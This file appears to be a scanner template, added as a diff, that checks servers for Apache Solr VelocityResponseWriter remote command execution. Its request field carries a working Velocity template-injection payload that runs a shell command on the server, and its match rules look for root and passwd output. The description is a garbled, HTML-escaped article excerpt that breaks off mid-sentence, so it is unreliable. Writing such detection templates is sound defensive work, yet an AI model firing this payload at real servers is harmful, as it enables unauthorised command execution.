@@ -1,0 +1,110 @@
+Id:
+VulnIde: 'vuln-Tss-6228'
+Name: 'Apache Solr 远程命令执行漏洞复现'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/solr/solr\_sample/select?q=1&&wt=velocity&v.template=custom&v.template.custom=%23set($x=%27%27)+%23set($rt=$x.class.forName(%27java.lang.Runtime%27))+%23set($chr=$x.class.forName(%27java.lang.Character%27))+%23set($str=$x.class.forName(%27java.lang.String%27))+%23set($ex=$rt.getRuntime().exec(%27ls%27))+$ex.waitFor()+%23set($out=$ex.getInputStream())+%23foreach($i+in+\[1..$out.available()\])$str.valueOf($chr.toChars($out.read()))%23end'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Apache Solr 远程命令执行漏洞复现
+  
+  【复现要点（语料节选）】
+  %3Cp%3E> 本文由 [简悦 SimpRead](%3Ca href="http://ksria.com/simpread/"%3Ehttp://ksria.com/simpread/%3C/a%3E) 转码， 原文地址 [mp.weixin.qq.com](%3Ca href="https://mp.weixin.qq.com/s/vhCBGlwEInKNU425HEfGNA"%3Ehttps://mp.weixin.qq.com/s/vhCBGlwEInKNU425HEfGNA%3C/a%3E)%3C/p%3E
+  %3Cp%3E%3Cem%3E%3Cstrong%3E声明%3C/strong%3E%3C/em%3E%3C/p%3E
+  %3Cp%3E由于传播、利用此文所提供的信息而造成的任何直接或者间接的后果及损失，均由使用者本人负责，雷神众测以及文章作者不为此承担任何责任。%3Cbr%3E
+  雷神众测拥有对此文章的修改和解释权。如欲转载或传播此文章，必须保证此文章的完整性，包括版权声明等全部内容。未经雷神众测允许，不得任意修改或者增减此文章内容，不得以任何方式将其用于商业目的。%3C/p%3E
+  %3Cp%3E%3Cem%3E**%3C/em%3E**No.1%3Cbr%3E
+  %3Cstrong%3E_%3C/strong%3E_%3C/p%3E
+  %3Cp%3E%3Cem%3E%3Cstrong%3E漏洞说明%3C/strong%3E%3C/em%3E%3C/p%3E
+  %3Cp%3E该漏洞的产生是由于两方面的原因：%3Cbr%3E
+  当攻击者可以直接访问 Solr 控制台时，可以通过发送类似 / 节点名 / config 的 POST 请求对该节点的配置文件做更改。%3C/p%3E
+  %3Cp%3EApache Solr 默认集成 VelocityResponseWriter 插件，在该插件的初始化参数中的 params.resource.loader.enabled 这个选项是用来控制是否允许参数资源加载器在 Solr 请求参数中指定模版，默认设置是 false。%3C/p%3E
+  %3Cp%3E当设置 params.resource.loader.enabled 为 true 时，将允许用户通过设置请求中的参数来指定相关资源的加载，这也就意味着攻击者可以通过构造一个具有威胁的攻击请求，在服务器上进行命令执行。%3C/p%3E
+  %3Cp%3E%3Cem%3E**%3C/em%3E**No.2%3Cbr%3E
+  %3Cstrong%3E_%3C/strong%3E_%3C/p%3E
+  %3Cp%3E%3Cem%3E%3Cstrong%3E漏洞影响范围%3C/strong%3E%3C/em%3E%3C/p%3E
+  %3Cp%3E5.4.1/5.5.0%3Cbr%3E
+  6.
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-12191）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=112191
+  https://mp.weixin.qq.com/s/vhCBGlwEInKNU425HEfGNA
+  https://mp.weixin.qq.com/s/vhCBGlwEInKNU425HEfGNA%3C/a%3E
+  https://github.com/vulhub/vulhub.git
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Apache Solr 远程命令执行漏洞复现
+    Description: |
+      【语料描述】Apache Solr 远程命令执行漏洞复现
+      
+      【复现要点（语料节选）】
+      %3Cp%3E> 本文由 [简悦 SimpRead](%3Ca href="http://ksria.com/simpread/"%3Ehttp://ksria.com/simpread/%3C/a%3E) 转码， 原文地址 [mp.weixin.qq.com](%3Ca href="https://mp.weixin.qq.com/s/vhCBGlwEInKNU425HEfGNA"%3Ehttps://mp.weixin.qq.com/s/vhCBGlwEInKNU425HEfGNA%3C/a%3E)%3C/p%3E
+      %3Cp%3E%3Cem%3E%3Cstrong%3E声明%3C/strong%3E%3C/em%3E%3C/p%3E
+      %3Cp%3E由于传播、利用此文所提供的信息而造成的任何直接或者间接的后果及损失，均由使用者本人负责，雷神众测以及文章作者不为此承担任何责任。%3Cbr%3E
+      雷神众测拥有对此文章的修改和解释权。如欲转载或传播此文章，必须保证此文章的完整性，包括版权声明等全部内容。未经雷神众测允许，不得任意修改或者增减此文章内容，不得以任何方式将其用于商业目的。%3C/p%3E
+      %3Cp%3E%3Cem%3E**%3C/em%3E**No.1%3Cbr%3E
+      %3Cstrong%3E_%3C/strong%3E_%3C/p%3E
+      %3Cp%3E%3Cem%3E%3Cstrong%3E漏洞说明%3C/strong%3E%3C/em%3E%3C/p%3E
+      %3Cp%3E该漏洞的产生是由于两方面的原因：%3Cbr%3E
+      当攻击者可以直接访问 Solr 控制台时，可以通过发送类似 / 节点名 / config 的 POST 请求对该节点的配置文件做更改。%3C/p%3E
+      %3Cp%3EApache Solr 默认集成 VelocityResponseWriter 插件，在该插件的初始化参数中的 params.resource.loader.enabled 这个选项是用来控制是否允许参数资源加载器在 Solr 请求参数中指定模版，默认设置是 false。%3C/p%3E
+      %3Cp%3E当设置 params.resource.loader.enabled 为 true 时，将允许用户通过设置请求中的参数来指定相关资源的加载，这也就意味着攻击者可以通过构造一个具有威胁的攻击请求，在服务器上进行命令执行。%3C/p%3E
+      %3Cp%3E%3Cem%3E**%3C/em%3E**No.2%3Cbr%3E
+      %3Cstrong%3E_%3C/strong%3E_%3C/p%3E
+      %3Cp%3E%3Cem%3E%3Cstrong%3E漏洞影响范围%3C/strong%3E%3C/em%3E%3C/p%3E
+      %3Cp%3E5.4.1/5.5.0%3Cbr%3E
+      6.
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-12191）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-12191)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-12191). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
